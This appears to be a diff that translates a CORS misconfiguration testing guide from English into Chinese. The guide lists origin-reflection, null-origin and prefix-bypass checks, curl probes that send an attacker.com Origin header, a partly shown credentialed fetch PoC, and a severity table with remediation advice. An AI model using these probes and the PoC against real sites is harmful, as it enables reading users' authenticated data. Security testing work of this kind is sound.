@@ -1,55 +1,55 @@
 ---
 name: cross_origin_policy_abuse
-description: CORS misconfiguration testing covering origin reflection, null origin, and credential leakage
+description: CORS 错误配置测试，涵盖来源反射、空来源和凭据泄露
 ---
 
-# CORS Misconfiguration
+# CORS 错误配置
 
-Cross-Origin Resource Sharing (CORS) misconfigurations allow attacker-controlled origins to read sensitive responses from APIs and authenticated endpoints.
+跨源资源共享（CORS）的错误配置允许攻击者控制的来源读取 API 和已认证端点的敏感响应。
 
-## Attack Surface
+## 攻击面
 
-**High-Value Targets**
-- REST/GraphQL APIs returning user data, tokens, or PII
-- Authenticated endpoints with `Access-Control-Allow-Credentials: true`
-- Internal/staging APIs exposed to the internet
+**高价值目标**
+- 返回用户数据、令牌或 PII 的 REST/GraphQL API
+- 带有 `Access-Control-Allow-Credentials: true` 的已认证端点
+- 暴露在互联网上的内部/预发布 API
 
-**Common Misconfigurations**
-- Reflected `Origin` header with credentials allowed
-- `Access-Control-Allow-Origin: null` accepted
-- Wildcard `*` with credentials (browser blocks this, but check for proxy quirks)
-- Partial-match origin validation (e.g., `evil-target.com` bypasses `target.com` suffix check)
-- Pre-domain match bypass: `targetevilsite.com`
+**常见错误配置**
+- 反射 `Origin` 头且允许凭据
+- 接受 `Access-Control-Allow-Origin: null`
+- 通配符 `*` 与凭据同时使用（浏览器会阻止此行为，但需检查代理的异常情况）
+- 部分匹配的来源验证（例如，`evil-target.com` 绕过 `target.com` 后缀检查）
+- 域名前缀匹配绕过：`targetevilsite.com`
 
-## Testing Methodology
+## 测试方法
 
-### Step 1 – Baseline Request
+### 步骤 1 – 基线请求
 ```
 curl -s -I -H "Origin: https://attacker.com" https://target.com/api/profile
 ```
-Check if `Access-Control-Allow-Origin: https://attacker.com` is reflected.
+检查 `Access-Control-Allow-Origin: https://attacker.com` 是否被反射。
 
-### Step 2 – Credentials Check
+### 步骤 2 – 凭据检查
 ```
 curl -s -I -H "Origin: https://attacker.com" https://target.com/api/profile
 ```
-If both of the following are present, it is exploitable:
+如果同时存在以下两项，则可被利用：
 - `Access-Control-Allow-Origin: https://attacker.com`
 - `Access-Control-Allow-Credentials: true`
 
-### Step 3 – Null Origin Test
+### 步骤 3 – 空来源测试
 ```
 curl -s -I -H "Origin: null" https://target.com/api/profile
 ```
-Null origin can be triggered from sandboxed iframes.
+空来源可以通过沙箱化 iframe 触发。
 
-### Step 4 – Subdomain / Prefix Bypass
-Try origins:
+### 步骤 4 – 子域名 / 前缀绕过
+尝试以下来源：
 - `https://target.com.attacker.com`
 - `https://attackertarget.com`
-- `https://sub.target.com` (if subdomains are trusted but one is compromised)
+- `https://sub.target.com`（如果子域名受信任但其中某个已被攻陷）
 
-### Step 5 – Exploit PoC
+### 步骤 5 – 漏洞利用 PoC
 ```html
 <script>
 fetch("https://target.com/api/profile", {credentials: "include"})
@@ -58,16 +58,16 @@ fetch("https://target.com/api/profile", {credentials: "include"})
 </script>
 ```
 
-## Severity Assessment
+## 严重程度评估
 
-| Condition | Severity |
+| 条件 | 严重程度 |
 |-----------|----------|
-| Authenticated sensitive data returned with reflected origin + credentials | Critical |
-| Internal API reachable from internet with wildcard | High |
-| Unauthenticated endpoint only | Low |
+| 已认证的敏感数据随反射的来源和凭据一同返回 | 严重 |
+| 内部 API 可从互联网访问且使用通配符 | 高 |
+| 仅限未认证的端点 | 低 |
 
-## Remediation
+## 修复建议
 
-- Maintain an explicit whitelist of allowed origins; never reflect the `Origin` header blindly
-- Never combine `Access-Control-Allow-Origin: *` with `Access-Control-Allow-Credentials: true`
-- Reject `null` origin for credentialed requests
+- 维护一个明确的允许来源白名单；切勿盲目反射 `Origin` 头
+- 切勿将 `Access-Control-Allow-Origin: *` 与 `Access-Control-Allow-Credentials: true` 同时使用
+- 对于需要凭据的请求，拒绝 `null` 来源
